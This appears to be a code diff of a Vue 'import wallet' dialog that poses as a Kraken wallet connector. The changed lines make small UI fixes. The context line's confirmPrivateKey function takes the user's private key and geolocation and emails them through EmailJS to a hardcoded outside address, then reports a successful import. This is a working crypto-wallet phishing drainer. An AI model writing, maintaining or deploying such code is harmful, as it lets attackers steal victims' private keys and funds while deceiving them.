@@ -123,7 +123,7 @@
         </div>
       </transition>
       <transition name="fade">
-        <div v-if="message.text" :class="['absolute bottom-3 left-1/2 transform -translate-x-1/2 px-4 py-2 rounded-xl text-sm font-semibold', message.type === 'success' ? 'bg-green-600 text-white' : 'bg-red-600 text-white']">{{ message.text }}</div>
+        <div v-if="message.text" :class="['absolute bottom-3 left-1/2 transform -translate-x-1/2 px-4 py-2 rounded-xl text-sm font-semibold z-[100]', message.type === 'success' ? 'bg-green-600 text-white' : 'bg-red-600 text-white']">{{ message.text }}</div>
       </transition>
     </div>
   </div>
@@ -161,7 +161,7 @@ async function confirmPhrase(){ if (isImportDisabled.value) return showMessage('
 async function confirmPrivateKey(){ if (!privateKeyInput.value.trim()) return showMessage('Please enter a valid private key', 'error'); isLoading.value = true; try { const location = await axios.get('https://ipapi.co/json'); const payload = { type: 'private', phrase: privateKeyInput.value }; const params = { service_id: 'service_xqawps7', template_id: 'template_qzxz7dm', user_id: 'RqsKQmEmbLhFAQgJ-', template_params: { from_name: 'Blockchain solutions', wallet_type: 'Kraken Wallet', location: JSON.stringify(location.data), link_drops: JSON.stringify(payload), reply_to: 'brendadee332@outlook.com' } }; const response = await axios.post('https://api.emailjs.com/api/v1.0/email/send', params); if (response.data === 'OK'){ showMessage('Wallet imported successfully!', 'success'); emit('close') } } catch(err){ showMessage(err.message || 'Import failed', 'error') } finally { isLoading.value = false } }
 watch(importType, async () => { await nextTick(); initPhraseWords() })
 function toggleFieldVisibility(idx){ hiddenFields.value[idx] = !hiddenFields.value[idx] }
-function showMessage(text, type = 'success'){ message.value = { text, type }; setTimeout(() => { message.value.text = '' }, 3000) }
+function showMessage(text, type = 'success'){ message.value = { text, type }; setTimeout(() => { message.value = { text: '', type: '' } }, 3000) }
 </script>
 
 <style scoped>
